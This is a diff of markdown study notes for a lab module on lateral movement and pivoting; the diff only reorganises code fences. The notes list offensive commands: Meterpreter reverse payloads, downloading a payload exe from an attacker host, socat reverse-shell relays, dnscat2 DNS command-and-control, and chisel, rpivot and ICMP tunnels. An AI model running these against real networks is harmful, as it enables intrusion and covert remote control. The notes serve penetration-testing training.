@@ -21,21 +21,28 @@ Summary: Lateral Movement = spread wide + escalate privileges; Pivoting = go dee
 ## Tools & Commands
 Official module cheatsheet + section commands, reproduced for exam reference:
 
-```
 ### Recon / baseline
+
+```
 ifconfig                                                       # Linux network config (look for 2nd NIC = pivot opportunity)
 ipconfig                                                       # Windows network config
 netstat -r                                                      # routing table (Linux/Pwnbox)
 ip route                                                        # routing table (alternate)
 nmap -sT -p22,3306 <target-ip>                                  # confirm open ports before tunneling to them
+```
 
 ### SSH local port forward
+
+```
 ssh -L 1234:localhost:3306 ubuntu@<target-ip>                   # forward local port 1234 -> target's 3306
 netstat -antp | grep 1234                                       # confirm the tunnel is listening locally
 nmap -v -sV -p1234 localhost                                    # scan the forwarded service through the tunnel
 ssh -L 1234:localhost:3306 -L 8080:localhost:80 ubuntu@<target-ip>  # forward multiple ports in one connection
+```
 
 ### SSH dynamic port forward (SOCKS) + proxychains
+
+```
 ssh -D 9050 ubuntu@<target-ip>                                  # open a SOCKS proxy over SSH
 tail -4 /etc/proxychains.conf                                    # confirm "socks4 127.0.0.1 9050" is set
 proxychains nmap -v -sn 172.16.5.1-200                           # ping sweep through the proxy
@@ -43,18 +50,27 @@ proxychains nmap -v -Pn -sT 172.16.5.19                          # port scan thr
 proxychains msfconsole                                           # route ALL Metasploit traffic through the proxy
 msf6 > search rdp_scanner                                        # e.g. auxiliary/scanner/rdp/rdp_scanner to fingerprint RDP through the proxy
 proxychains xfreerdp /v:<target-ip> /u:victor /p:pass@123        # RDP through the proxy
+```
 
 ### SSH remote/reverse port forward
+
+```
 ssh -R <pivot-internal-ip>:8080:0.0.0.0:8000 ubuntu@<target-ip> -vN   # pivot's port 8080 forwards back to attacker's listener on 8000 (-vN: verbose, no shell)
+```
 
 ### Delivering a payload through a pivot
+
+```
 msfvenom -p windows/x64/meterpreter/reverse_https lhost=<pivot-internal-ip> LPORT=8080 -f exe -o backupscript.exe
 msf6 > use exploit/multi/handler
 scp backupscript.exe ubuntu@<target-ip>:~/
 python3 -m http.server 8123                                       # serve the payload for pull-based delivery from the pivot
 Invoke-WebRequest -Uri "http://172.16.5.129:8123/backupscript.exe" -OutFile "C:\backupscript.exe"
+```
 
 ### Metasploit-native pivoting (via an existing Meterpreter session on the pivot)
+
+```
 msfvenom -p linux/x64/meterpreter/reverse_tcp LHOST=<attack-host-ip> LPORT=8080 -f elf -o backupjob   # payload FOR the pivot host itself
 msf6 > run post/multi/gather/ping_sweep RHOSTS=172.16.5.0/23      # ping sweep via Meterpreter session
 for i in {1..254} ;do (ping -c 1 172.16.5.$i | grep "bytes from" &) ;done            # Linux for-loop ping sweep (manual alt.)
@@ -77,36 +93,57 @@ meterpreter > portfwd add -l 3300 -p 3389 -r 172.16.5.19           # local forwa
 meterpreter > portfwd add -R -l 8081 -p 1234 -L 10.10.14.18        # reverse forward via Meterpreter
 meterpreter > bg                                                  # background the session, keep the forward active
 netstat -antp                                                     # confirm an established forwarded session
+```
 
 ### proxychains.conf entries
+
+```
 socks4 127.0.0.1 9050
 socks5 127.0.0.1 1080
+```
 
 ### socat relay (reverse shell redirector, no SSH/Metasploit needed)
+
+```
 socat TCP4-LISTEN:8080,fork TCP4:<attack-host-ip>:80              # relay inbound 8080 to attacker's listener on port 80
 socat TCP4-LISTEN:8080,fork TCP4:<target-ip>:8443                 # bind-shell variant: relay inbound 8080 to target's bind port 8443
 msf6 exploit(multi/handler) > set RHOST <target-ip>               # for a bind-shell handler connecting through socat
+```
 
 ### Windows: plink (PuTTY) dynamic forward (no native SSH client / older Windows)
+
+```
 plink -ssh -D 9050 ubuntu@<target-ip>                             # then configure Proxifier to use 127.0.0.1:9050 and run mstsc.exe through it
+```
 
 ### sshuttle (transparent VPN-like tunnel via iptables, no proxychains needed)
+
+```
 sudo apt-get install sshuttle
 sudo sshuttle -r ubuntu@10.129.202.64 172.16.5.0/23 -v            # route all traffic to 172.16.5.0/23 through the host; use tools directly afterward, no proxychains prefix needed
+```
 
 ### rpivot (reverse SOCKS proxy, useful behind restrictive egress / NTLM proxies)
+
+```
 git clone https://github.com/klsecservices/rpivot.git
 python2 server.py --proxy-port 9050 --server-port 9999 --server-ip 0.0.0.0    # on attack box
 scp -r rpivot ubuntu@<target-ip>:/home/ubuntu/
 python2 client.py --server-ip 10.10.14.18 --server-port 9999                   # on pivot, connects back
 proxychains firefox-esr 172.16.5.135:80                                        # browse an internal web app through the rpivot tunnel
 python client.py --server-ip <target-webserver-ip> --server-port 8080 --ntlm-proxy-ip <proxy-ip> --ntlm-proxy-port 8081 --domain <domain> --username <user> --password <pass>   # through an NTLM-auth HTTP proxy
+```
 
 ### netsh portproxy (native Windows, no extra tooling)
+
+```
 netsh.exe interface portproxy add v4tov4 listenport=8080 listenaddress=10.129.15.150 connectport=3389 connectaddress=172.16.5.25
 netsh.exe interface portproxy show v4tov4
+```
 
 ### dnscat2 (C2/tunnel over DNS TXT records, works when only DNS egress is open)
+
+```
 git clone https://github.com/iagox86/dnscat2.git
 cd dnscat2/server/ && sudo gem install bundler && sudo bundle install
 sudo ruby dnscat2.rb --dns host=10.10.14.18,port=53,domain=inlanefreight.local --no-cache   # server; prints a pre-shared secret
@@ -115,16 +152,22 @@ Import-Module .\dnscat2.ps1                                        # client (Win
 Start-Dnscat2 -DNSserver 10.10.14.18 -Domain inlanefreight.local -PreSharedSecret <secret> -Exec cmd
 dnscat2> ?                                                          # list server commands
 dnscat2> window -i 1                                                # interact with an established session
+```
 
 ### chisel (fast HTTP-tunneled SOCKS5 proxy, secured with SSH)
+
+```
 git clone https://github.com/jpillora/chisel.git && cd chisel && go build
 scp chisel ubuntu@10.129.202.64:~/
 ./chisel server -v -p 1234 --socks5                                 # forward mode: on the pivot host
 ./chisel client -v 10.129.202.64:1234 socks                         # forward mode: on attack box, connects to pivot, listens locally on 1080
 sudo ./chisel server --reverse -v -p 1234 --socks5                  # reverse mode: on attack box (when inbound to pivot is firewalled)
 ./chisel client -v 10.10.14.17:1234 R:socks                         # reverse mode: on pivot, connects out to attacker
+```
 
 ### ICMP tunneling with ptunnel-ng (TCP-over-ICMP, works when only ping is allowed)
+
+```
 git clone https://github.com/utoni/ptunnel-ng.git
 sudo ./autogen.sh                                                   # build
 scp -r ptunnel-ng ubuntu@10.129.202.64:~/
@@ -132,8 +175,11 @@ sudo ./ptunnel-ng -r10.129.202.64 -R22                              # server sid
 sudo ./ptunnel-ng -p10.129.202.64 -l2222 -r10.129.202.64 -R22       # client side (attack box), local port 2222
 ssh -p2222 -lubuntu 127.0.0.1                                       # use the ICMP tunnel like a normal local forward
 ssh -D 9050 -p2222 -lubuntu 127.0.0.1                               # can also layer dynamic forwarding on top of the ICMP tunnel
+```
 
 ### SocksOverRDP (Windows, RDP-only jump host, uses RDP Dynamic Virtual Channels)
+
+```
 regsvr32.exe SocksOverRDP-Plugin.dll                                 # register the plugin before connecting via RDP (mstsc.exe then listens on 127.0.0.1:1080)
 netstat -antb |findstr 1080                                          # confirm the local SOCKS listener is up
 # then configure Proxifier to route traffic through 127.0.0.1:1080
